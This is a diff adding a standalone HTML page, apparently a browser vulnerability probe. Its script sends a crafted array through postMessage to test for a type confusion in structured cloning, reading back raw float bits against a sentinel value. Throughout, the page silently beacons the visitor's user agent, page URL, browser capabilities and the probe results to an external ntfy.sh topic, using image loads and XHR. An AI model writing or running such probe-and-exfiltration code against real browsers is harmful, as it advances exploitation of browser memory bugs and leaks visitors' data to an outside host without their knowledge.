@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>pm6</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:15px/1.5 monospace;padding:10px}
+  #big{font:22px/1.35 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #sent{color:#9a85b8;white-space:pre-wrap;margin-top:12px;font-size:12px}
+</style>
+</head>
+<body>
+<div id="big">pm6 starting…</div>
+<div id="sent"></div>
+<script>
+// Self-contained reporter. No helper file, no fetch, no XHR: an <img> GET to the
+// sink's publish endpoint is a plain subresource load, so no CORS rule applies and
+// there is no opaque-response ambiguity. Every line is <= 900 chars, one request
+// each, each tagged with a sequence number so gaps are visible from the log.
+(function () {
+  "use strict";
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var BASE = "https://ntfy.sh/" + TOPIC + "/publish?message=";
+  var big = document.getElementById("big");
+  var sentEl = document.getElementById("sent");
+  var seq = 0;
+
+  function send(line) {
+    seq++;
+    var text = "PM6 " + seq + " " + line;
+    try {
+      var img = new Image();
+      img.src = BASE + encodeURIComponent(text);
+    } catch (e) {}
+    try {
+      console.log("[PM6] " + text);
+      sentEl.textContent += text + "\n";
+    } catch (e) {}
+    // Belt and braces: a tiny XHR too, so if images are ever blocked we still try.
+    try {
+      var x = new XMLHttpRequest();
+      x.open("POST", "https://ntfy.sh/" + TOPIC, true);
+      x.setRequestHeader("Content-Type", "text/plain");
+      x.send(text);
+    } catch (e) {}
+  }
+
+  function bits(n) {
+    try {
+      var f = new Float64Array(1), u = new Uint32Array(f.buffer);
+      f[0] = n;
+      return (u[1] >>> 0).toString(16).padStart(8, "0") + (u[0] >>> 0).toString(16).padStart(8, "0");
+    } catch (e) { return "?"; }
+  }
+
+  send("START ua=" + navigator.userAgent.slice(0, 120) + " href=" + location.href.slice(0, 80));
+  send("CAPS structuredClone=" + (typeof structuredClone) + " indexedDB=" + (!!window.indexedDB) +
+    " Worker=" + (typeof Worker) + " MessageChannel=" + (typeof MessageChannel));
+
+  var FILLER = 0xfffd, CI = 0xffff, SENTINEL = 1234567.891;
+  var ref = { kind: "ref" };
+  var filler = new Array(FILLER);
+  filler[0] = 1n << 40n;
+  for (var i = 1; i < FILLER - 1; i++) filler[i] = {};
+  filler[FILLER - 1] = SENTINEL;
+  var root = new Array(CI + 1);
+  root[0] = filler; root[1] = ref; root[2] = ref; root[CI] = -64000;
+
+  var done = false;
+  function finish(ev, st, why) {
+    if (done) return;
+    done = true;
+    var out = "event=" + ev + " why=" + why;
+    out += " isArray=" + (Array.isArray(st));
+    out += " len=" + (st && st.length);
+    out += " dup=" + (st && st[1] === st[2]);
+    var v = null;
+    try { v = st[2]; } catch (e) {}
+    out += " slotType=" + (v === null ? "null" : typeof v);
+    if (typeof v === "number") {
+      out += " val=" + String(v).slice(0, 20);
+      out += " bits=0x" + bits(v);
+      out += " sentinel=" + (v === SENTINEL);
+    } else if (v && typeof v === "object") {
+      var k = -1; try { k = Object.keys(v).length; } catch (e) {}
+      out += " keys=" + k;
+    }
+    big.textContent = out;
+    send("RESULT " + out);
+  }
+
+  try {
+    window.addEventListener("message", function (e) { finish("message", e.data, "ok"); });
+    window.postMessage(root, "*");
+    setTimeout(function () { finish("timeout", null, "5s"); }, 5000);
+  } catch (e) {
+    finish("throw", null, e.name);
+  }
+})();
+</script>
+</body>
+</html>
